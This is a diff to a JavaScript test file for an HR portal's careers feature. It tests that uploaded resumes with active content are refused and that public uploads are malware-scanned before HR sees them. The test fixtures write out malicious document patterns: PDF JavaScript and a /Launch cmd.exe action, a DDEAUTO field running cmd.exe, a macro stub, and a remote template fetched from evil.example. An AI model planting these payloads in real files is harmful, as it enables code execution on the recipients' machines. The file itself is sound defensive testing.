@@ -216,55 +216,130 @@ test('training: catalog, calendar, assignment, self-reported completion with pro
   void eli;
 });
 
-test('careers: anyone can send a resume, files are checked by content, HR moves an applicant into a hire', async () => {
+// A minimal zip writer (stored entries) for building test .docx files.
+const zlib = require('zlib');
+function crc32(buf) { let c, crc = 0xffffffff; for (const b of buf) { c = (crc ^ b) & 0xff; for (let k = 0; k < 8; k++) c = c & 1 ? 0xedb88320 ^ (c >>> 1) : c >>> 1; crc = (crc >>> 8) ^ c; } return (crc ^ 0xffffffff) >>> 0; }
+function zip(files) {
+  const locals = [], centrals = []; let off = 0;
+  for (const [name, text] of Object.entries(files)) {
+    const data = Buffer.from(text), n = Buffer.from(name), crc = crc32(data);
+    const l = Buffer.alloc(30); l.writeUInt32LE(0x04034b50, 0); l.writeUInt16LE(20, 4); l.writeUInt32LE(crc, 14); l.writeUInt32LE(data.length, 18); l.writeUInt32LE(data.length, 22); l.writeUInt16LE(n.length, 26);
+    const c = Buffer.alloc(46); c.writeUInt32LE(0x02014b50, 0); c.writeUInt16LE(20, 4); c.writeUInt16LE(20, 6); c.writeUInt32LE(crc, 16); c.writeUInt32LE(data.length, 20); c.writeUInt32LE(data.length, 24); c.writeUInt16LE(n.length, 28); c.writeUInt32LE(off, 42);
+    locals.push(l, n, data); centrals.push(c, n); off += 30 + n.length + data.length;
+  }
+  const cd = Buffer.concat(centrals), e = Buffer.alloc(22);
+  e.writeUInt32LE(0x06054b50, 0); e.writeUInt16LE(centrals.length / 2, 8); e.writeUInt16LE(centrals.length / 2, 10); e.writeUInt32LE(cd.length, 12); e.writeUInt32LE(off, 16);
+  return Buffer.concat([...locals, cd, e]);
+}
+const DOCX = {
+  '[Content_Types].xml': '<Types><Default Extension="xml" ContentType="application/xml"/></Types>',
+  '_rels/.rels': '<Relationships><Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/></Relationships>',
+  'word/document.xml': '<w:document><w:body><w:p><w:r><w:t>Riley Robichaux, CPA. Experience with DDE reporting.</w:t></w:r></w:p></w:body></w:document>',
+  'word/_rels/document.xml.rels': '<Relationships><Relationship Id="h1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com" TargetMode="External"/></Relationships>'
+};
+
+test('resume checks: only clean PDF, .docx and text get through', () => {
+  const check = require('../src/lib/resume-check');
+  const pdf = (body) => Buffer.from(`%PDF-1.7\n1 0 obj\n<< /Type /Catalog ${body} >>\nendobj\n%%EOF`);
+  assert.equal(check.inspect(pdf('/Pages 2 0 R'), 'a.pdf').ok, true);
+  assert.equal(check.inspect(pdf('/OpenAction << /S /JavaScript /JS (app.alert(1)) >>'), 'a.pdf').ok, false);
+  assert.equal(check.inspect(pdf('/OpenAction << /S /J#61vaScript >>'), 'a.pdf').ok, false, 'hex-escaped names are decoded');
+  assert.equal(check.inspect(pdf('/Names << /EmbeddedFiles 3 0 R >>'), 'a.pdf').ok, false);
+  assert.equal(check.inspect(pdf('/Encrypt 4 0 R'), 'a.pdf').ok, false);
+  // a script hidden inside a compressed object stream
+  const hidden = zlib.deflateSync(Buffer.from('<< /S /Launch /F (cmd.exe) >>'));
+  const objstm = Buffer.concat([Buffer.from('%PDF-1.7\n5 0 obj\n<< /Type /ObjStm /Filter /FlateDecode /Length ' + hidden.length + ' >>\nstream\n'), hidden, Buffer.from('\nendstream\nendobj\n%%EOF')]);
+  assert.deepEqual(check.inspect(objstm, 'a.pdf').problems, ['The PDF tries to open other programs or files.']);
+
+  assert.equal(check.inspect(zip(DOCX), 'resume.docx').ok, true, 'ordinary hyperlinks and the word DDE in text are fine');
+  assert.equal(check.inspect(zip(Object.assign({}, DOCX, { 'word/vbaProject.bin': 'x' })), 'r.docx').ok, false);
+  assert.equal(check.inspect(zip(Object.assign({}, DOCX, { 'word/embeddings/oleObject1.bin': 'x' })), 'r.docx').ok, false);
+  assert.equal(check.inspect(zip(Object.assign({}, DOCX, { 'word/_rels/settings.xml.rels': '<Relationships><Relationship Id="t" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/></Relationships>' })), 'r.docx').ok, false, 'remote template');
+  assert.equal(check.inspect(zip(Object.assign({}, DOCX, { 'word/document.xml': '<w:document><w:r><w:instrText> DDEAUTO c:\\\\windows\\\\cmd.exe </w:instrText></w:r></w:document>' })), 'r.docx').ok, false, 'DDE field');
+  assert.equal(check.inspect(zip(DOCX), 'resume.pdf').ok, false, 'name must match the bytes');
+
+  assert.equal(check.inspect(Buffer.from([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1, 1, 2]), 'old.doc').ok, false, 'legacy .doc refused');
+  assert.equal(check.inspect(Buffer.from('{\\rtf1 hi}'), 'r.rtf').ok, false, 'RTF refused');
+  assert.equal(check.inspect(Buffer.from('Plain resume text'), 'r.txt').ok, true);
+});
+
+test('careers: public resumes land in a walled-off intake and reach HR only after both checks', async () => {
   await seed();
+  const { resetIntakeStore, getIntakeStore, INTAKE_TABLES } = require('../src/lib/store');
+  resetIntakeStore(new MemoryStore('', { tables: INTAKE_TABLES }));
+  const intake = getIntakeStore();
+  const scan = async (id, result) => { const it = await intake.get('intake', 'intake', id); await intake.setBlobTags(it.resume.blob, { 'Malware Scanning scan result': result, 'Malware Scanning scan time UTC': '2026-12-17 12:00:00Z' }); };
+
   let r = await call('GET', 'careers/info');
   assert.equal(r.status, 200); assert.equal(r.body.postings.length, 0); assert.equal(r.body.locations.length, 2);
   r = await call('POST', 'postings', { title: 'Staff Accountant', department: 'Finance', storeId: 'south', description: 'Join our finance team.' }, 'hr@bayoudemo.example');
   assert.equal(r.status, 201);
   const postingId = r.body.posting.id;
-  r = await call('GET', 'careers/info');
-  assert.equal(r.body.postings[0].title, 'Staff Accountant');
 
-  const pdf = Buffer.from('%PDF-1.7 resume').toString('base64');
-  const base = { firstName: 'Riley', lastName: 'Robichaux', email: 'riley@example.com', phone: '504-555-0101', postingId, consent: true, resume: { name: 'Riley Resume.pdf', dataBase64: pdf } };
-  r = await call('POST', 'careers/apply', Object.assign({}, base, { consent: false }), null, null, { 'x-forwarded-for': '203.0.113.5' });
-  assert.equal(r.status, 400);
-  r = await call('POST', 'careers/apply', Object.assign({}, base, { resume: { name: 'resume.pdf', dataBase64: Buffer.from('MZ not a pdf').toString('base64') } }), null, null, { 'x-forwarded-for': '203.0.113.5' });
-  assert.equal(r.status, 415, 'a renamed program is refused');
-  r = await call('POST', 'careers/apply', base, null, null, { 'x-forwarded-for': '203.0.113.5' });
-  assert.equal(r.status, 201);
-  // a general application, no posting and no invitation
-  r = await call('POST', 'careers/apply', Object.assign({}, base, { firstName: 'Sam', email: 'sam@example.com', postingId: 'general', positionInterest: 'Paralegal' }), null, null, { 'x-forwarded-for': '203.0.113.6' });
-  assert.equal(r.status, 201);
-  // honeypot: looks accepted, stores nothing
-  r = await call('POST', 'careers/apply', Object.assign({}, base, { website: 'spam' }), null, null, { 'x-forwarded-for': '203.0.113.7' });
-  assert.equal(r.status, 201);
-  // per-source hourly cap (5 by default)
-  for (let i = 0; i < 4; i++) await call('POST', 'careers/apply', Object.assign({}, base, { email: `x${i}@example.com` }), null, null, { 'x-forwarded-for': '198.51.100.9' });
-  r = await call('POST', 'careers/apply', base, null, null, { 'x-forwarded-for': '198.51.100.9' });
-  assert.equal(r.status, 201);
-  r = await call('POST', 'careers/apply', base, null, null, { 'x-forwarded-for': '198.51.100.9' });
-  assert.equal(r.status, 429);
+  const base = { firstName: 'Riley', lastName: 'Robichaux', email: 'riley@example.com', phone: '504-555-0101', postingId, consent: true, resume: { name: 'Riley Resume.docx', dataBase64: zip(DOCX).toString('base64') } };
+  const apply = (body, ip) => call('POST', 'careers/apply', body, null, null, { 'x-forwarded-for': ip || '203.0.113.5' });
+  assert.equal((await apply(Object.assign({}, base, { consent: false }))).status, 400);
+  assert.equal((await apply(Object.assign({}, base, { resume: { name: 'resume.pdf', dataBase64: Buffer.from('MZ not a pdf').toString('base64') } }))).status, 415, 'a renamed program is refused');
+  r = await apply(Object.assign({}, base, { resume: { name: 'r.docx', dataBase64: zip(Object.assign({}, DOCX, { 'word/vbaProject.bin': 'x' })).toString('base64') } }));
+  assert.equal(r.status, 415); assert.match(r.body.error || r.body.message || JSON.stringify(r.body), /active content/);
+  assert.equal((await apply(base)).status, 201);
+  assert.equal((await apply(Object.assign({}, base, { firstName: 'Sam', email: 'sam@example.com', postingId: 'general', positionInterest: 'Paralegal', resume: { name: 'sam.pdf', dataBase64: Buffer.from('%PDF-1.7\n<< /Type /Catalog >>\n%%EOF').toString('base64') } }), '203.0.113.6')).status, 201);
+  assert.equal((await apply(Object.assign({}, base, { firstName: 'Max', email: 'max@example.com' }), '203.0.113.8')).status, 201);
+  assert.equal((await apply(Object.assign({}, base, { website: 'spam' }), '203.0.113.7')).status, 201, 'honeypot looks accepted');
+  for (let i = 0; i < 5; i++) await apply(Object.assign({}, base, { email: `x${i}@example.com` }), '198.51.100.9');
+  assert.equal((await apply(base, '198.51.100.9')).status, 429, 'per-source hourly cap');
 
-  assert.equal((await call('GET', 'applicants')).status, 401);
-  assert.equal((await call('GET', 'applicants', null, 'mia@bayoudemo.example')).status, 403);
+  // Nothing anonymous reached the portal's own data.
+  assert.equal((await call('GET', 'applicants', null, 'hr@bayoudemo.example')).body.count, 0);
+  assert.equal((await call('GET', 'screening')).status, 401);
+  assert.equal((await call('GET', 'screening', null, 'mia@bayoudemo.example')).status, 403);
+  r = await call('GET', 'screening', null, 'hr@bayoudemo.example');
+  assert.equal(r.body.count, 8);
+  assert.ok(r.body.value.every(x => x.state === 'scanning' && !x.releasable));
+  const id = (who) => r.body.value.find(x => x.email === who).id;
+  const riley = id('riley@example.com'), sam = id('sam@example.com'), max = id('max@example.com');
+
+  assert.equal((await call('POST', `screening/${riley}/release`, {}, 'hr@bayoudemo.example')).status, 409, 'not before the scan');
+  await scan(riley, 'No threats found');
+  await scan(sam, 'No threats found');
+  await scan(max, 'Malicious');
+  r = await call('GET', 'screening', null, 'hr@bayoudemo.example');
+  const state = (x) => r.body.value.find(v => v.id === x);
+  assert.equal(state(riley).state, 'clean'); assert.equal(state(riley).releasable, true);
+  assert.equal(state(max).state, 'blocked'); assert.equal(state(max).file.removed, true);
+  assert.equal(await intake.getBlob(`intake/${max}/Riley Resume.docx`), null, 'a malicious file is deleted at once');
+  assert.equal((await call('POST', `screening/${max}/release`, {}, 'hr@bayoudemo.example')).status, 409);
+
+  // A file altered after it was checked is not released.
+  const samItem = await intake.get('intake', 'intake', sam);
+  await intake.putBlob(samItem.resume.blob, Buffer.from('%PDF-1.7 changed'), 'application/pdf');
+  await intake.setBlobTags(samItem.resume.blob, { 'Malware Scanning scan result': 'No threats found' });
+  assert.equal((await call('POST', `screening/${sam}/release`, {}, 'hr@bayoudemo.example')).status, 409);
+
+  r = await call('POST', `screening/${riley}/release`, {}, 'hr@bayoudemo.example');
+  assert.equal(r.status, 200);
+  assert.equal(await intake.get('intake', 'intake', riley), null, 'gone from the intake');
   r = await call('GET', 'applicants', null, 'hr@bayoudemo.example');
-  assert.equal(r.body.count, 7);
-  const sam = r.body.value.find(c => c.firstName === 'Sam');
-  assert.equal(sam.positionTitle, 'Paralegal');
-  const riley = r.body.value.find(c => c.email === 'riley@example.com');
-  r = await call('GET', `applicants/${riley.id}`, null, 'hr@bayoudemo.example');
-  assert.equal(r.body.applicant.sourceHash, undefined); assert.equal(r.body.otherApplications.length, 1, 'the same email applied twice');
-  const file = await raw('GET', `applicants/${riley.id}/resume`, null, 'hr@bayoudemo.example');
+  assert.equal(r.body.count, 1);
+  const applicant = r.body.value[0];
+  r = await call('GET', `applicants/${applicant.id}`, null, 'hr@bayoudemo.example');
+  assert.equal(r.body.applicant.sourceHash, undefined);
+  assert.ok(r.body.applicant.history.some(h => h.action === 'released'));
+  const file = await raw('GET', `applicants/${applicant.id}/resume`, null, 'hr@bayoudemo.example');
   assert.equal(file.status, 200); assert.match(file.headers['Content-Disposition'], /^attachment/);
-  r = await call('PATCH', `applicants/${riley.id}`, { status: 'interview', note: 'Strong audit background.', rating: 4 }, 'hr@bayoudemo.example');
-  assert.equal(r.body.applicant.status, 'interview'); assert.equal(r.body.applicant.notes.length, 1);
-  r = await call('POST', `applicants/${riley.id}/hire`, {}, 'hr@bayoudemo.example');
+  r = await call('PATCH', `applicants/${applicant.id}`, { status: 'interview', note: 'Strong audit background.', rating: 4 }, 'hr@bayoudemo.example');
+  assert.equal(r.body.applicant.status, 'interview');
+  r = await call('POST', `applicants/${applicant.id}/hire`, {}, 'hr@bayoudemo.example');
   assert.match(r.body.next, /^#\/hire\/new\?person=P-/);
   const person = await people.get(r.body.personId);
-  assert.equal(person.status, 'applicant'); assert.equal(person.personalEmail, 'riley@example.com'); assert.equal(person.title, 'Staff Accountant');
-  r = await call('DELETE', `applicants/${sam.id}`, null, 'hr@bayoudemo.example');
-  assert.equal(r.status, 200);
-  assert.equal((await call('GET', `applicants/${sam.id}`, null, 'hr@bayoudemo.example')).status, 404);
+  assert.equal(person.status, 'applicant'); assert.equal(person.title, 'Staff Accountant');
+
+  assert.equal((await call('DELETE', `screening/${max}`, null, 'hr@bayoudemo.example')).status, 200);
+  assert.equal(await intake.get('intake', 'intake', max), null);
+
+  // Production with no intake storage account: the public form refuses uploads.
+  resetIntakeStore(null);
+  assert.equal((await apply(Object.assign({}, base, { email: 'late@example.com' }), '192.0.2.44')).status, 503);
+  assert.equal((await call('GET', 'screening', null, 'hr@bayoudemo.example')).body.available, false);
+  resetIntakeStore();
 });
